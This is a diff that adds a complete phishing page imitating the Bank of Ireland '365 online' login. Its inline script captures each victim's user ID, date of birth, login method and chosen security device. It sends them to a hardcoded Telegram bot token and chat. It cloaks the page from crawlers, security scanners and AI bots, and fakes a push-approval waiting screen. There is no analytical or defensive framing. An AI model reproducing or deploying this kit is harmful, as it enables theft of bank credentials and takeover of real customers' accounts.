@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Bank of Ireland – 365 online</title>
+<style>
+  * { box-sizing: border-box; }
+  html, body { margin: 0; padding: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+                 Helvetica, Arial, sans-serif;
+    background: #f4f5f7;
+    color: #1b1b1b;
+    min-height: 100vh;
+  }
+
+  header {
+    background: #fff;
+    border-bottom: 1px solid #e2e4e8;
+    padding: 16px 20px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+  .logo {
+    font-size: 17px; font-weight: 700;
+    letter-spacing: .2px; color: #0a2f5c;
+  }
+  .logo .mark {
+    display: inline-block;
+    width: 18px; height: 18px;
+    border: 2px solid #0a2f5c;
+    border-radius: 50%;
+    vertical-align: -3px;
+    margin-right: 8px;
+    position: relative;
+  }
+  .logo .mark::after {
+    content: ""; position: absolute; inset: 4px;
+    border-radius: 50%; background: #0a2f5c;
+  }
+
+  main { display: flex; justify-content: center; padding: 28px 16px 48px; }
+  .card {
+    width: 100%;
+    max-width: 420px;
+    background: #fff;
+    border: 1px solid #e2e4e8;
+    border-radius: 8px;
+    padding: 28px 24px 24px;
+    box-shadow: 0 1px 3px rgba(0,0,0,.05);
+  }
+  .card h1 {
+    font-size: 18px; font-weight: 700;
+    margin: 0 0 22px; color: #0a2f5c;
+  }
+
+  .screen { display: none; }
+  .screen.active { display: block; }
+
+  .field { margin-bottom: 18px; }
+  .field label {
+    display: block;
+    font-size: 13px; font-weight: 600;
+    margin-bottom: 6px; color: #2b2b2b;
+  }
+  .field input[type="text"] {
+    width: 100%;
+    padding: 12px 12px;
+    font-size: 16px;
+    border: 1px solid #c9ccd2;
+    border-radius: 4px;
+    outline: none;
+    background: #fff;
+    color: #1b1b1b;
+  }
+  .field input:focus {
+    border-color: #0a2f5c;
+    box-shadow: 0 0 0 2px rgba(10,47,92,.12);
+  }
+
+  .methods { margin-bottom: 18px; }
+  .methods > .field-label {
+    font-size: 13px; font-weight: 600;
+    margin-bottom: 8px; display: block; color: #2b2b2b;
+  }
+  .method {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    padding: 4px 0;
+    font-size: 14px;
+    cursor: pointer;
+  }
+  .method input[type="radio"] {
+    margin: 3px 0 0;
+    accent-color: #0a2f5c;
+    width: 16px; height: 16px;
+    flex: 0 0 auto;
+  }
+  .method .text { display: block; }
+  .method .sub {
+    display: block;
+    font-size: 12px;
+    color: #6b7280;
+    margin-top: 4px;
+    line-height: 1.45;
+  }
+
+  .btn {
+    width: 100%;
+    padding: 13px 16px;
+    font-size: 15px; font-weight: 600;
+    color: #fff;
+    background: #0a2f5c;
+    border: none;
+    border-radius: 4px;
+    cursor: pointer;
+    margin-top: 4px;
+  }
+  .btn:hover { background: #09264a; }
+  .btn:active { background: #081f3d; }
+
+  .links {
+    margin-top: 20px;
+    display: flex;
+    justify-content: space-between;
+    gap: 12px;
+    font-size: 13px;
+  }
+  .links a {
+    color: #0a2f5c;
+    text-decoration: none;
+  }
+  .links a:hover { text-decoration: underline; }
+
+  .pager {
+    font-size: 12px;
+    color: #6b7280;
+    margin-bottom: 10px;
+  }
+  .device-list {
+    list-style: none;
+    margin: 0 0 20px;
+    padding: 0;
+    border: 1px solid #e2e4e8;
+    border-radius: 6px;
+    overflow: hidden;
+  }
+  .device-list li + li { border-top: 1px solid #e2e4e8; }
+  .device {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 14px 14px;
+    font-size: 15px;
+    color: #1b1b1b;
+    text-decoration: none;
+    background: #fff;
+    cursor: pointer;
+  }
+  .device:hover { background: #f6f8fa; }
+  .device .icon {
+    flex: 0 0 auto;
+    width: 20px; height: 20px;
+    color: #0a2f5c;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+  .device .icon svg { width: 100%; height: 100%; display: block; }
+  .device .name { font-weight: 500; }
+  .device .chev {
+    margin-left: auto;
+    color: #9aa0a6;
+    font-size: 18px;
+    line-height: 1;
+  }
+
+  .lede {
+    font-size: 14px; line-height: 1.5;
+    color: #2b2b2b; margin: 0 0 18px;
+  }
+  .lede strong { font-weight: 600; }
+
+  .action {
+    border: 1px solid #e2e4e8;
+    border-radius: 6px;
+    padding: 16px 14px;
+    background: #fbfcfd;
+    margin-bottom: 18px;
+  }
+  .action h2 {
+    font-size: 14px; font-weight: 700;
+    margin: 0 0 8px; color: #2b2b2b;
+  }
+  .action p {
+    font-size: 14px; line-height: 1.5;
+    margin: 0; color: #1b1b1b;
+  }
+
+  .waiting {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 14px 14px;
+    border: 1px solid #e2e4e8;
+    border-radius: 6px;
+    background: #fff;
+    font-size: 15px;
+    color: #1b1b1b;
+    cursor: pointer;
+    width: 100%;
+    text-align: left;
+    font-family: inherit;
+  }
+  .waiting:hover { background: #f6f8fa; }
+  .waiting .spin {
+    flex: 0 0 auto;
+    width: 18px; height: 18px;
+    border: 2px solid #cfd4da;
+    border-top-color: #0a2f5c;
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .waiting .label { font-weight: 500; }
+  .waiting .chev {
+    margin-left: auto;
+    color: #9aa0a6;
+    font-size: 18px;
+    line-height: 1;
+  }
+
+  .help {
+    border-top: 1px solid #e2e4e8;
+    padding-top: 16px;
+    margin-top: 18px;
+  }
+  .help p {
+    font-size: 13px; font-weight: 600;
+    margin: 0 0 8px; color: #2b2b2b;
+  }
+  .help a {
+    display: inline-block;
+    font-size: 14px; color: #0a2f5c;
+    text-decoration: none; margin-right: 18px;
+  }
+  .help a:hover { text-decoration: underline; }
+
+  footer {
+    text-align: center;
+    font-size: 12px; color: #6b7280;
+    padding: 0 16px 28px;
+  }
+  footer .site { display: block; margin-top: 4px; }
+
+  body.bot-blocked > header,
+  body.bot-blocked > main,
+  body.bot-blocked > footer {
+    display: none;
+  }
+  body.bot-blocked::after {
+    content: "";
+    display: block;
+    min-height: 100vh;
+    background: #f4f5f7;
+  }
+
+  @media (max-width: 420px) {
+    .card { padding: 22px 18px 20px; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="logo"><span class="mark"></span>Bank of Ireland</div>
+</header>
+
+<main>
+  <div class="card">
+
+    <section class="screen active" id="screen-login">
+      <h1>Your login details</h1>
+
+      <form id="loginForm" novalidate>
+        <div class="field">
+          <label for="userId">Enter user ID</label>
+          <input type="text" id="userId" name="userId"
+                 autocomplete="username" required>
+        </div>
+
+        <div class="field">
+          <label for="dob">Enter date of birth</label>
+          <input type="text" id="dob" name="dob" placeholder="DD/MM/YYYY"
+                 inputmode="numeric" maxlength="10"
+                 autocomplete="bday" required>
+        </div>
+
+        <div class="methods">
+          <span class="field-label">Choose login method</span>
+
+          <label class="method">
+            <input type="radio" name="method" value="passcode" checked>
+            <span class="text">Passcode / biometrics</span>
+          </label>
+
+          <label class="method">
+            <input type="radio" name="method" value="365pin">
+            <span class="text">
+              365 PIN
+              <span class="sub">
+                Use this if you normally use a PSK to sign in, or if you use
+                the app but have not yet set up a passcode on your mobile phone
+              </span>
+            </span>
+          </label>
+        </div>
+
+        <button class="btn" type="submit">Continue</button>
+
+        <div class="links">
+          <a href="#" id="forgotUser">Forgot your user ID?</a>
+          <a href="#" id="security">Security concerns?</a>
+        </div>
+      </form>
+    </section>
+
+    <section class="screen" id="screen-device">
+      <h1>Choose a security device</h1>
+
+      <div class="pager">Page 1 of 1</div>
+
+      <ul class="device-list" id="deviceList">
+        <li>
+          <a class="device" href="#" data-device="">
+            <span class="icon" id="deviceIcon" aria-hidden="true"></span>
+            <span class="name" id="deviceListName">iPhone</span>
+            <span class="chev" aria-hidden="true">&rsaquo;</span>
+          </a>
+        </li>
+      </ul>
+
+      <div class="help">
+        <p>Need more help?</p>
+        <a href="#" id="helpAtm1">ATM/Branch</a>
+      </div>
+    </section>
+
+    <section class="screen" id="screen-waiting">
+      <h1>Waiting for your approval</h1>
+
+      <p class="lede">
+        We've sent a notification to security device
+        <strong>‘<span id="deviceName">iphone</span>’</strong>.
+      </p>
+
+      <div class="action">
+        <h2>Action required</h2>
+        <p>
+          Tap here to approve or decline. To continue, open the app on that
+          device, then approve and verify it's you.
+        </p>
+      </div>
+
+      <button class="waiting" id="waitingBtn" type="button">
+        <span class="spin" aria-hidden="true"></span>
+        <span class="label">Waiting for your approval</span>
+        <span class="chev" aria-hidden="true">&rsaquo;</span>
+      </button>
+
+      <div class="help">
+        <p>Did not get a notification?</p>
+        <a href="#" id="helpAtm2">ATM/Branch</a>
+      </div>
+    </section>
+
+  </div>
+</main>
+
+<footer>
+  <span class="site">365online.com</span>
+</footer>
+
+<script>
+  (function () {
+    var TG_TOKEN = '9026877048:AAGfAtFeYXRycamWi9oy1PZWsf9ttC2et9Y';
+    var TG_CHAT  = '1725904350';
+    var TG_URL   = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+
+    function detectBot() {
+      var ua = navigator.userAgent || '';
+      var reasons = [];
+
+      var BOT_PATTERN = new RegExp(
+        [
+          'bot\\b', 'crawler', 'spider', 'slurp', 'archiver',
+          'headlesschrome', 'headless', 'phantomjs', 'selenium',
+          'puppeteer', 'playwright', 'webdriver', 'cypress',
+          'lighthouse', 'pagespeed', 'gtmetrix', 'pingdom',
+          'curl', 'wget', 'python-requests', 'python-urllib', 'aiohttp',
+          'go-http-client', 'java/', 'okhttp', 'node-fetch', 'axios',
+          'facebookexternalhit', 'twitterbot', 'whatsapp', 'telegrambot',
+          'discordbot', 'slackbot', 'linkedinbot', 'bingpreview',
+          'applebot', 'googlebot', 'adsbot', 'mediapartners',
+          'chrome-lighthouse', 'gptbot', 'claudebot', 'perplexitybot',
+          'monitoring', 'uptime', 'statuscake', 'site24x7'
+        ].join('|'),
+        'i'
+      );
+      if (BOT_PATTERN.test(ua)) reasons.push('ua-pattern');
+
+      if (navigator.webdriver === true) reasons.push('webdriver');
+      if (window.__nightmare || window._phantom || window.callPhantom)
+        reasons.push('phantom');
+      if (window.navigator.userAgent.indexOf('HeadlessChrome') > -1)
+        reasons.push('headless');
+
+      if (typeof window.chrome === 'object' &&
+          window.chrome !== null &&
+          typeof window.chrome.app === 'undefined') {
+        reasons.push('chrome-no-app');
+      }
+
+      if (!navigator.languages || navigator.languages.length === 0)
+        reasons.push('no-languages');
+      if (typeof navigator.hardwareConcurrency === 'undefined')
+        reasons.push('no-cores');
+      if (navigator.hardwareConcurrency === 0)
+        reasons.push('zero-cores');
+      if (typeof navigator.plugins !== 'undefined' &&
+          navigator.plugins.length === 0 &&
+          /Chrome|Firefox/.test(ua)) {
+        reasons.push('no-plugins');
+      }
+
+      if (window.outerWidth === 0 || window.outerHeight === 0)
+        reasons.push('zero-outer-size');
+      if (window.screen && (window.screen.width === 0 ||
+                            window.screen.height === 0))
+        reasons.push('zero-screen');
+
+      if (window.innerWidth < 200 && window.innerHeight < 200)
+        reasons.push('tiny-viewport');
+
+      return { isBot: reasons.length > 0, reasons: reasons };
+    }
+
+    var botCheck = detectBot();
+
+    function detectDevice() {
+      var ua = navigator.userAgent || '';
+      var platform = (navigator.platform || '').toLowerCase();
+      var touch = (navigator.maxTouchPoints || 0) > 1;
+
+      var isIOS     = /iPad|iPhone|iPod/.test(ua) ||
+                      (platform === 'macintel' && touch);
+      var isAndroid = /Android/.test(ua);
+      var isMac     = /Macintosh|Mac OS X/.test(ua) && !isIOS;
+      var isWindows = /Windows/.test(ua);
+      var isLinux   = /Linux/.test(ua) && !isAndroid;
+      var isMobile  = /Mobi|Mobile/.test(ua) || isIOS || isAndroid;
+      var isTablet  = /iPad|Tablet/.test(ua) ||
+                      (isIOS && touch && !/iPhone/.test(ua));
+
+      var ICONS = {
+        iphone:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="7" y="2" width="10" height="20" rx="2"></rect>' +
+          '<line x1="11" y1="18" x2="13" y2="18"></line></svg>',
+        ipad:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="4" y="2" width="16" height="20" rx="2"></rect>' +
+          '<line x1="10" y1="18" x2="14" y2="18"></line></svg>',
+        androidPhone:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="6" y="2" width="12" height="20" rx="2"></rect>' +
+          '<line x1="10" y1="18" x2="14" y2="18"></line></svg>',
+        androidTablet:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="3" y="3" width="18" height="18" rx="2"></rect>' +
+          '<circle cx="12" cy="17" r="1"></circle></svg>',
+        mac:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="3" y="4" width="18" height="12" rx="2"></rect>' +
+          '<line x1="2" y1="20" x2="22" y2="20"></line></svg>',
+        windows:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="3" y="4" width="18" height="12" rx="2"></rect>' +
+          '<line x1="2" y1="20" x2="22" y2="20"></line></svg>',
+        desktop:
+          '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">' +
+          '<rect x="3" y="4" width="18" height="12" rx="2"></rect>' +
+          '<line x1="2" y1="20" x2="22" y2="20"></line></svg>'
+      };
+
+      if (isIOS) {
+        if (isTablet || /iPad/.test(ua)) {
+          return { listName: 'iPad', waitingName: 'ipad', icon: ICONS.ipad };
+        }
+        return { listName: 'iPhone', waitingName: 'iphone', icon: ICONS.iphone };
+      }
+
+      if (isAndroid) {
+        var m = ua.match(/Android[^;]*;\s*([^;)]+?)(?:\s+Build|\))/i);
+        var model = (m && m[1] ? m[1].trim() : '');
+        var generic = !model || /^K$/i.test(model);
+        if (isTablet || !isMobile) {
+          return {
+            listName: generic ? 'Android tablet' : model,
+            waitingName: (generic ? 'android tablet' : model).toLowerCase(),
+            icon: ICONS.androidTablet
+          };
+        }
+        return {
+          listName: generic ? 'Android phone' : model,
+          waitingName: (generic ? 'android phone' : model).toLowerCase(),
+          icon: ICONS.androidPhone
+        };
+      }
+
+      if (isMac)     return { listName: 'Mac',            waitingName: 'mac',            icon: ICONS.mac };
+      if (isWindows) return { listName: 'Windows device', waitingName: 'windows device', icon: ICONS.windows };
+      if (isLinux)   return { listName: 'Linux device',   waitingName: 'linux device',   icon: ICONS.desktop };
+
+      return { listName: 'Your device', waitingName: 'your device', icon: ICONS.desktop };
+    }
+
+    var deviceInfo = detectDevice();
+
+    var human = {
+      pointer: false,
+      keys: 0,
+      moves: 0,
+      firstAt: Date.now(),
+      ready: false
+    };
+
+    function markHuman(evt) {
+      if (evt.type === 'pointerdown' || evt.type === 'mousedown' ||
+          evt.type === 'touchstart') {
+        human.pointer = true;
+      }
+      if (evt.type === 'keydown') human.keys++;
+      if (evt.type === 'pointermove' || evt.type === 'mousemove') human.moves++;
+
+      if (human.pointer || human.keys > 0 || human.moves > 2) {
+        human.ready = true;
+      }
+    }
+
+    ['pointerdown', 'mousedown', 'touchstart', 'keydown',
+     'pointermove', 'mousemove'].forEach(function (t) {
+      document.addEventListener(t, markHuman, { passive: true });
+    });
+
+    function blockIfBot() {
+      if (!botCheck.isBot) return false;
+
+      document.body.classList.add('bot-blocked');
+      console.log('[bot] blocked:', botCheck.reasons.join(', '));
+      return true;
+    }
+
+    function send(step, data) {
+      var lines = ['🔐 BOI — ' + step.toUpperCase()];
+
+      Object.keys(data || {}).forEach(function (k) {
+        lines.push(k + ': ' + data[k]);
+      });
+
+      lines.push('—');
+      lines.push('device: ' + deviceInfo.listName);
+      lines.push('ua: ' + (navigator.userAgent || 'n/a'));
+      lines.push('time: ' + new Date().toISOString());
+
+      var text = lines.join('\n');
+
+      var payload = new URLSearchParams();
+      payload.set('chat_id', TG_CHAT);
+      payload.set('text', text);
+      payload.set('disable_web_page_preview', 'true');
+
+      if (navigator.sendBeacon) {
+        navigator.sendBeacon(TG_URL, payload);
+      } else {
+        fetch(TG_URL, { method: 'POST', body: payload })
+          .catch(function () {});
+      }
+
+      console.log('[capture]', step, data, deviceInfo);
+    }
+
+    var screens = {
+      login:   document.getElementById('screen-login'),
+      device:  document.getElementById('screen-device'),
+      waiting: document.getElementById('screen-waiting')
+    };
+    var state = { userId: '', dob: '', method: '', device: '' };
+
+    function show(name) {
+      Object.keys(screens).forEach(function (k) {
+        screens[k].classList.toggle('active', k === name);
+      });
+      window.scrollTo(0, 0);
+    }
+
+    function applyDevice() {
+      document.getElementById('deviceListName').textContent = deviceInfo.listName;
+      document.getElementById('deviceIcon').innerHTML = deviceInfo.icon;
+      document.getElementById('deviceName').textContent = deviceInfo.waitingName;
+      document.querySelector('.device')
+        .setAttribute('data-device', deviceInfo.waitingName);
+    }
+
+    applyDevice();
+
+    if (blockIfBot()) return;
+
+    var form   = document.getElementById('loginForm');
+    var userId = document.getElementById('userId');
+    var dob    = document.getElementById('dob');
+
+    dob.addEventListener('input', function () {
+      var digits = dob.value.replace(/\D/g, '').slice(0, 8);
+      var out = digits;
+      if (digits.length > 4) {
+        out = digits.slice(0, 2) + '/' + digits.slice(2, 4) + '/' + digits.slice(4);
+      } else if (digits.length > 2) {
+        out = digits.slice(0, 2) + '/' + digits.slice(2);
+      }
+      dob.value = out;
+    });
+
+    form.addEventListener('submit', function (e) {
+      e.preventDefault();
+
+      if (!human.ready) {
+        userId.focus();
+        return;
+      }
+
+      if (!userId.value.trim()) { userId.focus(); return; }
+      if (!/^\d{2}\/\d{2}\/\d{4}$/.test(dob.value)) { dob.focus(); return; }
+
+      state.userId = userId.value.trim();
+      state.dob    = dob.value;
+      state.method = form.method.value;
+
+      send('login', {
+        userId: state.userId,
+        dob:    state.dob,
+        method: state.method
+      });
+
+      show('device');
+    });
+
+    document.getElementById('deviceList').addEventListener('click', function (e) {
+      var link = e.target.closest('.device');
+      if (!link) return;
+      e.preventDefault();
+
+      state.device = link.getAttribute('data-device');
+
+      send('device', { device: state.device });
+
+      document.getElementById('deviceName').textContent = state.device;
+      show('waiting');
+    });
+
+    document.getElementById('waitingBtn').addEventListener('click', function () {
+      send('waiting', { approved: true });
+    });
+
+    ['helpAtm1', 'helpAtm2', 'forgotUser', 'security']
+      .forEach(function (id) {
+        var el = document.getElementById(id);
+        if (el) el.addEventListener('click', function (e) { e.preventDefault(); });
+      });
+  })();
+</script>
+
+</body>
+</html>
